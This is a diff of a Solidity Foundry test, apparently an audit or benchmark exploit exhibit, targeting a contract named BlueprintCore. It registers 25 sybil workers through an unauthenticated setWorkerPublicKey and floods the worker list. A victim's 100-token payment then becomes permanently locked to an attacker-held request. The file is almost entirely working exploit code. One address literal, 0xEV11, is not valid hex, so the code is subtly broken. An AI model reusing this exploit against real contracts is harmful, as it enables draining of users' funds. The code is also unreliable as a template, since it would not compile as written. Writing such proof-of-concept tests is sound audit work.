@@ -1,67 +1,118 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../src/BlueprintCore.sol";
 
 contract Exploit_467_L01_r1 is ExhibitHarness {
     function exploit() internal override {
-        // ---- setup: admin configures payment token & costs (normal deployment) ----
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 10e18);
+        _impact("token_decimals", 18);
+
         address feeWallet = address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578);
+        uint256 cost = 100 ether;
 
-        // legit worker registers a public key
-        vm.prank(workerAddress);
-        blueprint.setWorkerPublicKey(hex"0201deadbeef");
+        // ---------- normal admin/protocol setup ----------
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
 
-        // ---- attack: arbitrary attacker registers itself as a "worker" ----
-        address attacker = makeAddr("attacker");
-        vm.startPrank(attacker);
-        blueprint.setWorkerPublicKey(hex"0201evilkey");
+        // ---------- victim setup (normal user) ----------
+        address victim = vm.addr(0xB0B);
+        mockToken.mint(victim, 1000 ether);
+
+        // ---------- attacker: sybil worker registration ----------
+        uint256 numFake = 25;
+        address[] memory fakes = new address[](numFake);
+        for (uint256 i = 0; i < numFake; i++) {
+            fakes[i] = vm.addr(0xEV11 + i);
+        }
+        bytes memory fakeKey = hex"deadbeefdeadbeefdeadbeefdeadbeefdeadbeef";
+
+        // core unauthenticated action: any address registers itself as a worker
+        vm.startPrank(fakes[0]);
+        bool ok = _bypass(
+            "anyoneRegistersWorkerPublicKey",
+            address(blueprint),
+            abi.encodeCall(BlueprintCore.setWorkerPublicKey, (fakeKey))
+        );
+        assertTrue(ok, "attacker could not register as worker");
         vm.stopPrank();
 
-        // attacker now appears in the worker list / has a public key
-        bool found = false;
-        address[] memory workers = blueprint.getWorkerAddresses();
-        for (uint256 i = 0; i < workers.length; i++) {
-            if (workers[i] == attacker) found = true;
+        // flood the public worker list so any selection is attacker-controlled
+        for (uint256 i = 1; i < numFake; i++) {
+            vm.prank(fakes[i]);
+            blueprint.setWorkerPublicKey(fakeKey);
         }
-        assertTrue(found, "attacker not registered as worker");
-        assertEq(blueprint.getWorkerPublicKey(attacker), hex"0201evilkey");
 
-        // attacker can also freely overwrite its key (no access control at all)
-        vm.prank(attacker);
-        blueprint.setWorkerPublicKey(hex"0201evilkey2");
-        assertEq(blueprint.getWorkerPublicKey(attacker), hex"0201evilkey2");
+        address[] memory workers = blueprint.getWorkerAddresses();
+        assertGt(workers.length, 0, "no workers registered");
 
-        // ---- victim selects attacker as private worker and pays for agent creation ----
-        address victim = makeAddr("victim");
-        mockToken.mint(victim, 100e18);
+        // every listed worker is attacker-controlled
+        bool allFake = true;
+        for (uint256 i = 0; i < workers.length; i++) {
+            bool found = false;
+            for (uint256 j = 0; j < numFake; j++) {
+                if (workers[i] == fakes[j]) {
+                    found = true;
+                    break;
+                }
+            }
+            if (!found) {
+                allFake = false;
+            }
+        }
+        assertTrue(allFake, "worker list contains non-attacker workers");
+
+        // register what to measure BEFORE any funds move
+        _victim(victim);
+        _attacker(fakes[0]);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+
+        // ---------- victim picks a worker from the public list and pays ----------
+        address chosenWorker = workers[workers.length / 2];
+        assertTrue(blueprint.getWorkerPublicKey(chosenWorker).length > 0, "chosen worker has no public key");
+
+        bytes32 victimProject = keccak256("victim paid project");
+        uint256 victimBefore = mockToken.balanceOf(victim);
+
         vm.startPrank(victim);
-        mockToken.approve(address(blueprint), 10e18);
-        bytes32 reqId = blueprint.createAgentWithToken(
-            projectId, "ipfs://proposal", attacker, "app.crestal.network", address(mockToken)
+        mockToken.approve(address(blueprint), cost);
+        bytes32 requestID = blueprint.createAgentWithToken(
+            victimProject,
+            "base64ProposalEncryptedWithAttackerKey",
+            chosenWorker,
+            "https://server.example.com",
+            address(mockToken)
         );
         vm.stopPrank();
 
-        // victim's tokens were taken by the protocol
-        uint256 paid = mockToken.balanceOf(feeWallet);
-        assertEq(paid, 10e18, "victim payment not collected");
-        assertEq(mockToken.balanceOf(victim), 90e18);
+        // ---------- assert harmful outcome ----------
+        // victim lost the full fee, tokens sit in fee collection wallet, no refund path
+        assertEq(victimBefore - mockToken.balanceOf(victim), cost, "victim did not pay the fee");
+        assertEq(mockToken.balanceOf(feeWallet), cost, "fee not collected");
 
-        // deployment is locked to the attacker (Pickup) and attacker never fulfills it
-        (BlueprintCore.Status st, address w) = blueprint.requestDeploymentStatus(reqId);
-        assertTrue(st == BlueprintCore.Status.Pickup, "not picked by attacker");
-        assertEq(w, attacker, "attacker not the designated worker");
+        // the paid request is locked to the attacker worker (status Pickup)
+        (BlueprintCore.Status st, address reqWorker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup), "request not picked up by attacker worker");
+        assertEq(reqWorker, chosenWorker, "request not held by attacker worker");
 
-        // victim cannot reassign, cancel, or refund: no such path exists
-        vm.prank(victim);
-        vm.expectRevert();
-        blueprint.submitDeploymentRequest(projectId, reqId);
+        // victim cannot complete the deployment it paid for
+        vm.startPrank(victim);
+        try blueprint.submitProofOfDeployment(victimProject, requestID, "proof") {
+            assertTrue(false, "victim could submit proof for attacker-held request");
+        } catch {}
+        vm.stopPrank();
 
-        _impact("victim_loss", 10e18);
-        _impact("funds_at_risk", 10e18);
-        _impact("token_decimals", 18);
-        _impact("dos_blocked", 1);
-        emit log_named_string("broken_invariant", "any address can register as a worker and receive paid private deployment requests with no refund path");
+        // an honest worker cannot take over the paid request either
+        address honestWorker = vm.addr(0x9999);
+        vm.startPrank(honestWorker);
+        try blueprint.submitDeploymentRequest(victimProject, requestID) {
+            assertTrue(false, "honest worker could pick the already-locked request");
+        } catch {}
+        vm.stopPrank();
+
+        // request remains stuck with the attacker, who never acts: paid funds are unrecoverable
+        (st, reqWorker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup), "request escaped attacker lock");
+        assertEq(reqWorker, chosenWorker, "request escaped attacker worker");
     }
 }
